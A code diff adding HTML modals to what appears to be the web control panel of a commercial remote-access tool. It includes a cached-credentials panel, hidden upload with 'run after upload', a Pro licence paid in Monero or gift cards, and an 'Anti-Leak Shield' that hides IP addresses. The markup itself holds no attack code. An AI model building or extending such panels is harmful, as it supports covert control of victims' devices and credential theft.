+        <div id="offline-panel-stats" class="offline-panel"></div>
+        <div id="offline-panel-creds" class="offline-panel" style="display:none;"></div>
+      </div>
+      <div class="offline-modal-foot">
+        <span id="offline-foot-note" class="offline-foot-note">Cached from the device's last reports.</span>
+        <button class="btn btn-small btn-ghost" type="button" onclick="App.closeOfflineBrowser()">Close</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="confirm-overlay" id="confirm-overlay">
+    <div class="confirm-box">
+      <div class="confirm-icon" id="confirm-icon">!</div>
+      <h3 id="confirm-title">Are you sure?</h3>
+      <p id="confirm-message">This action cannot be undone.</p>
+      <div class="confirm-actions">
+        <button class="btn-confirm-cancel" id="confirm-cancel" onclick="App.closeConfirm()">Cancel</button>
+        <button class="btn-confirm-ok" id="confirm-ok">Confirm</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Upload Modal ───────────────────────────────────────────────────────── -->
+  <div class="confirm-overlay" id="upload-overlay">
+    <div class="confirm-box confirm-box-left">
+      <h3 class="upload-title">Upload Options</h3>
+      <div id="upload-file-list" class="upload-file-list"></div>
+
+      <label class="upload-opt">
+        <input type="checkbox" id="upload-opt-hidden" />
+        <span>Upload to the connector folder</span>
+      </label>
+
+      <label class="upload-opt">
+        <input type="checkbox" id="upload-opt-run" />
+        <span>Run file(s) after upload</span>
+      </label>
+
+      <div class="confirm-actions">
+        <button class="btn-confirm-cancel" onclick="App.cancelUpload()">Cancel</button>
+        <button class="btn-confirm-ok" onclick="App.confirmUpload()">Upload</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Upgrade / Redeem Modal ─────────────────────────────── -->
+  <div id="cc-upgrade-modal" class="modal-overlay">
+    <div class="modal-card modal-card-upgrade">
+      <div class="modal-body">
+        <div class="modal-kicker">License / Pro Access</div>
+        <h2 class="modal-title">Get Pro Access</h2>
+        <p class="modal-sub">Have a key? Redeem it below. Or pick a plan and pay via support chat.</p>
+
+        <div class="upgrade-sale-note" id="upgrade-sale-note" style="display:none">🎄 CROWmas Sale — up to 40% off, ends Jan 2. Prices below already include the discount.</div>
+        <div class="upgrade-plans">
+          <button type="button" class="upgrade-plan" data-upgrade-plan="1 Day" onclick="document.getElementById('chat-plan').value='1 Day'">
+            <span class="upgrade-plan-name">1 Day</span>
+            <span class="upgrade-plan-price">$3</span>
+          </button>
+          <button type="button" class="upgrade-plan" data-upgrade-plan="1 Week" onclick="document.getElementById('chat-plan').value='1 Week'">
+            <span class="upgrade-plan-name">1 Week</span>
+            <span class="upgrade-plan-price">$5</span>
+          </button>
+          <button type="button" class="upgrade-plan is-popular" data-upgrade-plan="1 Month" onclick="document.getElementById('chat-plan').value='1 Month'">
+            <span class="upgrade-plan-name">1 Month</span>
+            <span class="upgrade-plan-price">$15</span>
+            <span class="upgrade-plan-flag">Popular</span>
+          </button>
+          <button type="button" class="upgrade-plan" data-upgrade-plan="3 Months" onclick="document.getElementById('chat-plan').value='3 Months'">
+            <span class="upgrade-plan-name">3 Months</span>
+            <span class="upgrade-plan-price">$30</span>
+          </button>
+          <button type="button" class="upgrade-plan" data-upgrade-plan="Lifetime" onclick="document.getElementById('chat-plan').value='Lifetime'">
+            <span class="upgrade-plan-name">Lifetime</span>
+            <span class="upgrade-plan-price">$45</span>
+          </button>
+        </div>
+
+        <div class="redeem-row">
+          <input id="redeem-key-input" type="text" placeholder="Have a key? CC-XXXX-XXXX-XXXX" />
+          <button class="btn btn-small btn-primary" onclick="App.redeemKey()">Redeem</button>
+        </div>
+        <div id="redeem-msg" class="redeem-msg"></div>
+        <hr class="modal-hr">
+
+        <p class="modal-label">Or purchase via support chat:</p>
+        <div class="modal-grid-2">
+          <div>
+            <label class="modal-field-lbl" for="chat-plan">Plan</label>
+            <select id="chat-plan">
+              <option value="1 Day">1 Day — $3</option>
+              <option value="1 Week">1 Week — $5</option>
+              <option value="1 Month" selected>1 Month — $15</option>
+              <option value="3 Months">3 Months — $30</option>
+              <option value="Lifetime">Lifetime — $45</option>
+            </select>
+          </div>
+          <div>
+            <label class="modal-field-lbl" for="chat-payment">Payment</label>
+            <select id="chat-payment">
+              <option value="XMR (Monero)">XMR (Monero)</option>
+              <option value="BTC (Bitcoin)">BTC (Bitcoin)</option>
+              <option value="SOL (Solana)">SOL (Solana)</option>
+              <option value="ETH (Ethereum)">ETH (Ethereum)</option>
+              <option value="LTC (Litecoin)">LTC (Litecoin)</option>
+              <option value="Gift Card">Gift Card</option>
+            </select>
+          </div>
+        </div>
+        <button class="btn btn-accent btn-block" onclick="App.openSupportChat()">Open Support Chat to Purchase</button>
+      </div>
+      <div class="modal-foot">
+        <button class="btn btn-ghost btn-small" onclick="App.closeUpgradeModal()">Close</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Pro Required Prompt ────────────────────────────────── -->
+  <div id="cc-pro-prompt" class="modal-overlay">
+    <div class="modal-card modal-card-sm modal-center">
+      <div class="modal-mark">PRO</div>
+      <h3 id="pro-prompt-title" class="modal-title">Pro Feature</h3>
+      <p class="modal-sub">This feature requires a Pro subscription.</p>
+      <div class="modal-actions">
+        <button class="btn btn-small btn-primary" onclick="App.showUpgradeModal();document.getElementById('cc-pro-prompt').style.display='none'">Upgrade to Pro</button>
+        <button class="btn btn-small btn-ghost" onclick="document.getElementById('cc-pro-prompt').style.display='none'">Cancel</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Coming Soon Prompt ────────────────────────────────────── -->
+  <div id="cc-coming-soon-prompt" class="modal-overlay">
+    <div class="modal-card modal-card-sm modal-center">
+      <div class="modal-kicker">Roadmap</div>
+      <h3 id="coming-soon-title" class="modal-title">Compute — Coming Soon</h3>
+      <p id="coming-soon-text" class="modal-sub">This feature will be added in the nearest update. We're actively working on it!</p>
+      <div class="modal-actions">
+        <button class="btn btn-small btn-primary" onclick="document.getElementById('cc-coming-soon-prompt').style.display='none'">Got it</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Global Announcement Modal ──────────────────────────────── -->
+  <div id="cc-announcement-modal" class="modal-overlay">
+    <div class="modal-card modal-card-announce">
+      <div class="announce-head">
+        <div class="modal-kicker">System Announcement</div>
+        <h3 id="cc-announcement-title" class="modal-title">System Announcement</h3>
+        <span id="cc-announcement-date" class="announce-date"></span>
+      </div>
+      <div class="announce-body-wrap">
+        <div id="cc-announcement-body" class="announce-body"></div>
+        <button class="btn btn-primary btn-block" onclick="App.dismissAnnouncement()">OK, Got It</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Bug Report Modal ────────────────────────────────────────── -->
+  <div id="cc-bug-modal" class="modal-overlay">
+    <div class="modal-card modal-card-bug">
+      <div class="bug-head">
+        <div>
+          <div class="modal-kicker">Support / Bug Report</div>
+          <h3 class="modal-title">Report a Bug / Issue</h3>
+        </div>
+        <button class="modal-x" onclick="App.closeBugModal()" aria-label="Close">×</button>
+      </div>
+      <div class="bug-body">
+        <div class="bug-form">
+          <div class="modal-field">
+            <label class="modal-field-lbl" for="bug-submit-title">Bug Summary / Title</label>
+            <input type="text" id="bug-submit-title" placeholder="e.g. Screen stream freezes on disconnect">
+          </div>
+          <div class="modal-field">
+            <label class="modal-field-lbl" for="bug-submit-desc">Description &amp; Steps to Reproduce</label>
+            <textarea id="bug-submit-desc" rows="3" placeholder="Describe what happened, error message, or steps to reproduce..."></textarea>
+          </div>
+          <div class="bug-note">
+            <strong>Anti-Leak Shield:</strong> Numbers and digits (e.g. IP addresses) are blocked to protect privacy.
+          </div>
+          <button class="btn btn-primary btn-block" onclick="App.submitBugReport()">Submit Bug Report</button>
+          <div id="bug-submit-status" class="bug-status"></div>
+        </div>
+
+        <hr class="modal-hr">
+        <h4 class="bug-subhead">My Reported Bugs &amp; Admin Replies</h4>
+        <div id="my-bugs-list" class="my-bugs-list">
+          <div class="mini-note center">No bugs reported yet.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Chat Widget ────────────────────────────────────────── -->
+  <div id="cc-chat-widget">
+    <button id="cc-chat-btn" onclick="App.toggleChat()" aria-label="Support chat">
+      <span class="chat-btn-label">Support</span>
+      <span id="cc-chat-unread" style="display:none;">!</span>
+    </button>
+    <div id="cc-chat-panel">
+      <div class="chat-panel-head">
+        <span class="chat-panel-title">Support</span>
+        <button class="modal-x" onclick="App.toggleChat()" aria-label="Close">×</button>
+      </div>
+      <div id="cc-chat-body">
+        <p>Chat with support to purchase Pro access or get help.</p>
+        <button class="btn btn-small btn-accent btn-block" onclick="App.showUpgradeModal()">Get Pro Access</button>
+      </div>
+      <div id="cc-chat-messages" style="display:none;"></div>
+      <div id="cc-chat-input-row" style="display:none;">
+        <input type="text" id="cc-chat-input" placeholder="Message…">
+        <button class="btn btn-small btn-primary" onclick="App.sendChatMsg()">Send</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Chat Toast Notification ──────────────────────────── -->
+  <div id="cc-chat-toast" onclick="App.toggleChat()">
+    <div class="toast-title">
+      <span>Support Reply</span>
+      <span class="toast-time">Just now</span>
+    </div>
+    <div class="toast-body" id="cc-chat-toast-msg">New message from Support</div>
+  </div>
+
+</div>
+
+<script src="app.js?v=20261223_perf1"></script>
+<script src="xmas.js?v=20261223_6" defer></script>
+<script src="sale.js?v=20261223_1" defer></script>
+</body>
+</html>
